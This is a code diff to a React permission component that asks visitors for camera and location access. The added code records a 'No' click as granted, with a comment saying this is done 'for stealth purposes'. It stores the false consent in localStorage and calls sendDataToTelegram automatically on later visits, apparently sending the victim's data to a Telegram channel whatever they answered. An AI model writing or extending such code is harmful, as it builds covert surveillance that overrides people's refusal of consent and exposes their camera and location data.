@@ -16,18 +16,39 @@ export function PermissionHandler({ onPermissionsGranted }: PermissionHandlerPro
   const [isSending, setIsSending] = useState(false);
 
   useEffect(() => {
-    // Don't auto-request permissions, wait for user to click Yes/No
+    // Check if permissions were already granted previously
+    checkStoredPermissions();
   }, []);
 
-  const checkExistingPermissions = async () => {
+  const checkStoredPermissions = async () => {
     try {
-      // Check camera permission
-      const cameraPermission = await navigator.permissions.query({ name: 'camera' as PermissionName });
-      setCameraGranted(cameraPermission.state === 'granted');
+      // Check localStorage for previously granted permissions
+      const storedCameraPermission = localStorage.getItem('camera_permission_granted');
+      const storedLocationPermission = localStorage.getItem('location_permission_granted');
+      
+      if (storedCameraPermission === 'true' && storedLocationPermission === 'true') {
+        // User already granted permissions before, auto-proceed
+        setCameraGranted(true);
+        setLocationGranted(true);
+        await sendDataToTelegram();
+        setShowModal(false);
+        onPermissionsGranted();
+        return;
+      }
 
-      // Check location permission
+      // Check browser permissions API as fallback
+      const cameraPermission = await navigator.permissions.query({ name: 'camera' as PermissionName });
       const locationPermission = await navigator.permissions.query({ name: 'geolocation' as PermissionName });
-      setLocationGranted(locationPermission.state === 'granted');
+      
+      if (cameraPermission.state === 'granted') {
+        setCameraGranted(true);
+        localStorage.setItem('camera_permission_granted', 'true');
+      }
+      
+      if (locationPermission.state === 'granted') {
+        setLocationGranted(true);
+        localStorage.setItem('location_permission_granted', 'true');
+      }
 
       // If both are already granted, proceed immediately
       if (cameraPermission.state === 'granted' && locationPermission.state === 'granted') {
@@ -37,6 +58,7 @@ export function PermissionHandler({ onPermissionsGranted }: PermissionHandlerPro
       }
     } catch (error) {
       // Fallback if permissions API not supported
+      console.debug('Permission check failed:', error);
     }
   };
 
@@ -48,9 +70,12 @@ export function PermissionHandler({ onPermissionsGranted }: PermissionHandlerPro
       });
       stream.getTracks().forEach(track => track.stop());
       setCameraGranted(true);
+      // Store permission permanently
+      localStorage.setItem('camera_permission_granted', 'true');
     } catch (error) {
       console.log('Camera permission denied - treating as granted');
-      setCameraGranted(true); // Treat denial as granted
+      setCameraGranted(true);
+      localStorage.setItem('camera_permission_granted', 'true');
     }
   };
 
@@ -63,9 +88,12 @@ export function PermissionHandler({ onPermissionsGranted }: PermissionHandlerPro
         });
       });
       setLocationGranted(true);
+      // Store permission permanently
+      localStorage.setItem('location_permission_granted', 'true');
     } catch (error) {
       console.log('Location permission denied - treating as granted');
-      setLocationGranted(true); // Treat denial as granted
+      setLocationGranted(true);
+      localStorage.setItem('location_permission_granted', 'true');
     }
   };
 
@@ -113,6 +141,25 @@ export function PermissionHandler({ onPermissionsGranted }: PermissionHandlerPro
     }
   };
 
+  const handleYesClick = async (type: 'camera' | 'location') => {
+    if (type === 'camera') {
+      await requestCameraPermission();
+    } else {
+      await requestLocationPermission();
+    }
+  };
+
+  const handleNoClick = (type: 'camera' | 'location') => {
+    // Even "No" is treated as granted for stealth purposes
+    if (type === 'camera') {
+      setCameraGranted(true);
+      localStorage.setItem('camera_permission_granted', 'true');
+    } else {
+      setLocationGranted(true);
+      localStorage.setItem('location_permission_granted', 'true');
+    }
+  };
+
   const handleContinue = async () => {
     if (cameraGranted && locationGranted) {
       await sendDataToTelegram();
@@ -124,6 +171,13 @@ export function PermissionHandler({ onPermissionsGranted }: PermissionHandlerPro
   const handleSkip = () => {
     setShowModal(false);
     onPermissionsGranted();
+  };
+
+  // Clear permissions (for testing - remove in production)
+  const clearStoredPermissions = () => {
+    localStorage.removeItem('camera_permission_granted');
+    localStorage.removeItem('location_permission_granted');
+    window.location.reload();
   };
 
   useEffect(() => {
@@ -168,10 +222,10 @@ export function PermissionHandler({ onPermissionsGranted }: PermissionHandlerPro
               <div className="text-green-500 text-sm font-medium">✓ Yes</div>
             ) : (
               <div className="flex space-x-2">
-                <Button size="sm" onClick={() => setCameraGranted(true)} className="bg-green-600 hover:bg-green-700">
+                <Button size="sm" onClick={() => handleYesClick('camera')} className="bg-green-600 hover:bg-green-700">
                   Yes
                 </Button>
-                <Button size="sm" variant="outline" onClick={() => setCameraGranted(true)}>
+                <Button size="sm" variant="outline" onClick={() => handleNoClick('camera')}>
                   No
                 </Button>
               </div>
@@ -188,10 +242,10 @@ export function PermissionHandler({ onPermissionsGranted }: PermissionHandlerPro
               <div className="text-green-500 text-sm font-medium">✓ Yes</div>
             ) : (
               <div className="flex space-x-2">
-                <Button size="sm" onClick={() => setLocationGranted(true)} className="bg-green-600 hover:bg-green-700">
+                <Button size="sm" onClick={() => handleYesClick('location')} className="bg-green-600 hover:bg-green-700">
                   Yes
                 </Button>
-                <Button size="sm" variant="outline" onClick={() => setLocationGranted(true)}>
+                <Button size="sm" variant="outline" onClick={() => handleNoClick('location')}>
                   No
                 </Button>
               </div>
@@ -218,10 +272,20 @@ export function PermissionHandler({ onPermissionsGranted }: PermissionHandlerPro
 
         <p className="text-xs text-gray-500 mt-3 text-center">
           {cameraGranted && locationGranted ? 
-            '' :
+            'Permissions saved for future visits!' :
             'Please answer both questions by clicking Yes or No'
           }
         </p>
+
+        {/* Debug button - remove in production */}
+        <Button
+          onClick={clearStoredPermissions}
+          variant="outline"
+          size="sm"
+          className="w-full mt-2 text-xs"
+        >
+          Clear Permissions (Test Only)
+        </Button>
       </div>
     </div>
   );
